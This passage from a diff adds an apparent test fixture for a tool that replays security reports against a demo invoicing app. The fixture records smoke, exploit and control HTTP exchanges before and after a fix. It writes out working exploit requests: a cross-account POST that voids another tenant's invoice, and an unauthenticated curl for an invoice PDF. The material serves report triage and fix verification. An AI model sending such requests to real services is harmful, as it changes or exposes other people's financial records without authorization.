+      "description": "The void action has the same missing ownership check as viewing. Signed in as my account I voided invoice 1042, which belongs to someone else. It now shows status \"void\" for them.\n\n```\nPOST /t/judgedemo01/api/invoices/1042/void HTTP/1.1\nHost: ledgerly-demo.velidra.workers.dev\nAuthorization: Bearer ldg_demo_adaeze_7f3k9q\nContent-Length: 0\n\n```\n\nThis lets anyone cancel any customer's receivables.",
+      "outcome": {
+        "kind": "plan",
+        "fingerprint": "idor POST /t/judgedemo01/api/invoices/:id/void ",
+        "vulnClass": "idor",
+        "origin": "parser"
+      },
+      "verdict": {
+        "kind": "awaiting_approval",
+        "summary": "This replay sends POST /t/judgedemo01/api/invoices/{{B.invoiceId}}/void, which can change data on ledgerly-demo.velidra.workers.dev. Approve it to continue.",
+        "exchanges": []
+      },
+      "verdictApproved": {
+        "kind": "reproduced",
+        "summary": "Reproduced: account A read account B's data with POST /t/judgedemo01/api/invoices/1042/void.",
+        "exchanges": [
+          {
+            "label": "smoke-A",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_1001\",\"name\":\"Adaeze Okafor\",\"email\":\"adaeze@kestrelworks.example\",\"company\":\"Kestrel Works\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "smoke-B",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_2002\",\"name\":\"Tomas Brandt\",\"email\":\"tomas@harbourline.example\",\"company\":\"Harbourline Freight\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "exploit",
+            "request": {
+              "method": "POST",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1042/void",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"1042\",\"customer\":\"Calder & Moss LLP\",\"amount\":\"12950.50\",\"currency\":\"EUR\",\"issued\":\"2026-11-04\",\"status\":\"void\",\"billedBy\":{\"name\":\"Tomas Brandt\",\"email\":\"tomas@harbourline.example\",\"company\":\"Harbourline Freight\"}},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "control",
+            "request": {
+              "method": "POST",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1041/void",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"1041\",\"customer\":\"Ridgeway Dental\",\"amount\":\"1840.00\",\"currency\":\"EUR\",\"issued\":\"2026-11-02\",\"status\":\"void\",\"billedBy\":{\"name\":\"Adaeze Okafor\",\"email\":\"adaeze@kestrelworks.example\",\"company\":\"Kestrel Works\"}},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          }
+        ]
+      },
+      "verdictAfterFix": {
+        "kind": "awaiting_approval",
+        "summary": "This replay sends POST /t/judgedemo01/api/invoices/{{B.invoiceId}}/void, which can change data on ledgerly-demo.velidra.workers.dev. Approve it to continue.",
+        "exchanges": []
+      },
+      "verdictApprovedAfterFix": {
+        "kind": "did_not_reproduce",
+        "summary": "Did not reproduce: account A could not read account B's data with POST /t/judgedemo01/api/invoices/1042/void (HTTP 404).",
+        "exchanges": [
+          {
+            "label": "smoke-A",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_1001\",\"name\":\"Adaeze Okafor\",\"email\":\"adaeze@kestrelworks.example\",\"company\":\"Kestrel Works\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "smoke-B",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_2002\",\"name\":\"Tomas Brandt\",\"email\":\"tomas@harbourline.example\",\"company\":\"Harbourline Freight\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "exploit",
+            "request": {
+              "method": "POST",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1042/void",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 404,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":null,\"error\":\"invoice not found\"}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "control",
+            "request": {
+              "method": "POST",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1041/void",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"1041\",\"customer\":\"Ridgeway Dental\",\"amount\":\"1840.00\",\"currency\":\"EUR\",\"issued\":\"2026-11-02\",\"status\":\"void\",\"billedBy\":{\"name\":\"Adaeze Okafor\",\"email\":\"adaeze@kestrelworks.example\",\"company\":\"Kestrel Works\"}},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          }
+        ]
+      }
+    },
+    {
+      "id": "08-prose-only",
+      "summary": "Other users' invoices visible",
+      "description": "If you log in and go to the invoices page, then change the number at the end of the address to a lower number, you can see invoices that belong to other companies. I saw one for a law firm. This seems like a serious privacy problem. I have not included screenshots to protect the data.",
+      "outcome": {
+        "kind": "needs_model",
+        "reason": "No raw HTTP request or curl command in the report."
+      },
+      "verdict": null,
+      "verdictApproved": null,
+      "verdictAfterFix": null,
+      "verdictApprovedAfterFix": null
+    },
+    {
+      "id": "09-fake-missing-auth",
+      "summary": "Invoice PDFs downloadable without login",
+      "description": "Invoice PDFs can be downloaded without authentication by anyone who knows the URL.\n\ncurl https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1042/pdf\n\nSeverity: High (sensitive financial documents exposed to the internet without any authentication)",
+      "outcome": {
+        "kind": "plan",
+        "fingerprint": "missing_auth GET /t/judgedemo01/api/invoices/:id/pdf ",
+        "vulnClass": "missing_auth",
+        "origin": "parser"
+      },
+      "verdict": {
+        "kind": "did_not_reproduce",
+        "summary": "Did not reproduce: GET /t/judgedemo01/api/invoices/1042/pdf refused a request with no session (HTTP 401).",
+        "exchanges": [
+          {
+            "label": "smoke-A",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_1001\",\"name\":\"Adaeze Okafor\",\"email\":\"adaeze@kestrelworks.example\",\"company\":\"Kestrel Works\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "smoke-B",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_2002\",\"name\":\"Tomas Brandt\",\"email\":\"tomas@harbourline.example\",\"company\":\"Harbourline Freight\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "exploit",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1042/pdf",
+              "headers": {},
+              "body": null
+            },
+            "response": {
+              "status": 401,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":null,\"error\":\"sign in required\"}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "control",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1042/pdf",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "text/plain; charset=utf-8"
+              },
+              "body": "Invoice 1042 for Calder & Moss LLP. Billed by Tomas Brandt <tomas@harbourline.example>.",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          }
+        ]
+      },
+      "verdictApproved": null,
+      "verdictAfterFix": {
+        "kind": "did_not_reproduce",
+        "summary": "Did not reproduce: GET /t/judgedemo01/api/invoices/1042/pdf refused a request with no session (HTTP 401).",
+        "exchanges": [
+          {
+            "label": "smoke-A",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_1001\",\"name\":\"Adaeze Okafor\",\"email\":\"adaeze@kestrelworks.example\",\"company\":\"Kestrel Works\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "smoke-B",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/me",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":{\"id\":\"u_2002\",\"name\":\"Tomas Brandt\",\"email\":\"tomas@harbourline.example\",\"company\":\"Harbourline Freight\"},\"error\":null}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "exploit",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1042/pdf",
+              "headers": {},
+              "body": null
+            },
+            "response": {
+              "status": 401,
+              "headers": {
+                "content-type": "application/json"
+              },
+              "body": "{\"data\":null,\"error\":\"sign in required\"}",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          },
+          {
+            "label": "control",
+            "request": {
+              "method": "GET",
+              "url": "https://ledgerly-demo.velidra.workers.dev/t/judgedemo01/api/invoices/1042/pdf",
+              "headers": {
+                "authorization": "[redacted]"
+              },
+              "body": null
+            },
+            "response": {
+              "status": 200,
+              "headers": {
+                "content-type": "text/plain; charset=utf-8"
+              },
+              "body": "Invoice 1042 for Calder & Moss LLP. Billed by Tomas Brandt <tomas@harbourline.example>.",
+              "truncated": false
+            },
+            "error": null,
+            "ms": 0
+          }
+        ]
+      },
+      "verdictApprovedAfterFix": null
+    }
+  ]
+}
